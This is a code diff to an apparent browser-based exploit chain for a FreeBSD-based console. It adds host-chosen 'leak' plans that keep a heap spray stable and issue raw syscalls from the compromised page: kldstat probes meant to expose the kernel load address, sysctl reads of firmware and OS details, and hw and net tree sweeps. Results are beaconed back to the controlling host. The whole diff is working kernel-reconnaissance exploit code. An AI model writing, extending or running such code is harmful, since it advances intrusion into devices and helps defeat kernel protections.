@@ -81,6 +81,27 @@ function krecon_build_requests() {
   KRECON_METAS.push({ kind: 'val', name: 'pid' });
   KRECON_METAS.push({ kind: 'skip', name: 'notify' });
 
+  // host-controlled batch plan (see /zeta/plan.json): the chain's heap layout
+  // is calibrated around a batch of ~108 calls; oversized batches break the
+  // spray (THENABLE_STAGE_BOUNDS). leak1 = Tier-1 probes only (~6 calls,
+  // closest to pristine); leak2/leak3 = minimal content set + one mib sweep.
+  const mode = window.KRECON_PLAN || 'full';
+  beacon('KRECON-PLAN', 'mode=' + mode);
+  if (mode === 'leak1') {
+    leak_plan_tier1();
+    return KRECON_REQUESTS;
+  }
+  if (mode === 'leak2') {
+    krecon_min();
+    leak_plan_mib(6, 31, 'hw');
+    return KRECON_REQUESTS;
+  }
+  if (mode === 'leak3') {
+    krecon_min();
+    leak_plan_mib(4, 41, 'net');
+    return KRECON_REQUESTS;
+  }
+
   // identity
   krecon_req(SYSCALL.getuid, [], { kind: 'val', name: 'uid' });
   krecon_req(SYSCALL.is_in_sandbox, [], { kind: 'val', name: 'sandbox' });
@@ -133,7 +154,9 @@ function krecon_build_requests() {
     krecon_req(SYSCALL.open, [path.buf, O_RDONLY, 0], { kind: 'val', name: 'open:' + dev });
   }
 
-  leak_plan();
+  leak_plan_tier1();
+  leak_plan_mib(6, 31, 'hw');
+  leak_plan_mib(4, 41, 'net');
   return KRECON_REQUESTS;
 }
 
@@ -175,7 +198,32 @@ function leak_buf_cksum(buf, length) {
   return (sum2 << 16) | sum1;
 }
 
-function leak_plan() {
+// minimal content regression for the leak2/leak3 plans: kernel-memory
+// strings + fw, 8 calls, keeps the boot-string verification alive per run
+function krecon_min() {
+  const fw_name = krecon_string_arg('kern.sdk_version');
+  const fw_mib = malloc(8);
+  const fw_xlen = malloc(8);
+  write64(fw_xlen, 0x70);
+  krecon_req(SYSCALL.sysctl, [0x300000000, 2, fw_mib, fw_xlen, fw_name.buf, fw_name.len], { kind: 'skip', name: 'fw-translate' });
+  const fw_buf = malloc(8);
+  const fw_len = malloc(8);
+  write64(fw_len, 8);
+  krecon_req(SYSCALL.sysctl, [fw_mib, 2, fw_buf, fw_len, 0, 0], { kind: 'fw', name: 'fw', buf: fw_buf, len: 8 });
+  krecon_read([1, 1], 0x80, { kind: 'text', name: 'ostype' });
+  krecon_read([1, 2], 0x80, { kind: 'text', name: 'osrelease' });
+  krecon_read([1, 4], 0x200, { kind: 'text', name: 'version' });
+  krecon_read([1, 3], 8, { kind: 'u32', name: 'osrevision' });
+  krecon_read([1, 21], 16, { kind: 'hex', name: 'boottime' });
+}
+
+// A3 mib taxonomy sweep for one top-level tree
+function leak_plan_mib(top, count, prefix) {
+  for (let k = 0; k < count; k++) krecon_probe([top, k], prefix + k, { leak: true, id: 'A3', call: 'sysctl [' + top + ',' + k + ']', args_summary: 'old=NULL,oldlenp=slot' });
+}
+
+// Tier 1: direct VA exposure probes
+function leak_plan_tier1() {
   // A1a: kldstat(-1, stat) with stat.name = "kernel". FreeBSD kldstat(2)
   // resolves by name when id = -1; stat.address = kernel load VA if the
   // call is permitted on retail. FreeBSD amd64 kldstat = 148 (0x94).
@@ -213,11 +261,6 @@ function leak_plan() {
     args_summary: 'function=RTP_LOOKUP,pid=0',
   });
 
-  // A3: full low-level mib taxonomy — the sweep only covered {1,1..24} and
-  // {1,14,x}. CTL_HW=6 and CTL_NET=4 subtrees get errno per node:
-  // EPERM = present-but-blocked, ENOENT = absent.
-  for (let k = 0; k < 31; k++) krecon_probe([6, k], 'hw' + k, { leak: true, id: 'A3', call: 'sysctl [6,' + k + ']', args_summary: 'old=NULL,oldlenp=slot' });
-  for (let k = 0; k < 41; k++) krecon_probe([4, k], 'net' + k, { leak: true, id: 'A3', call: 'sysctl [4,' + k + ']', args_summary: 'old=NULL,oldlenp=slot' });
 }
 //#endregion
 //#endregion
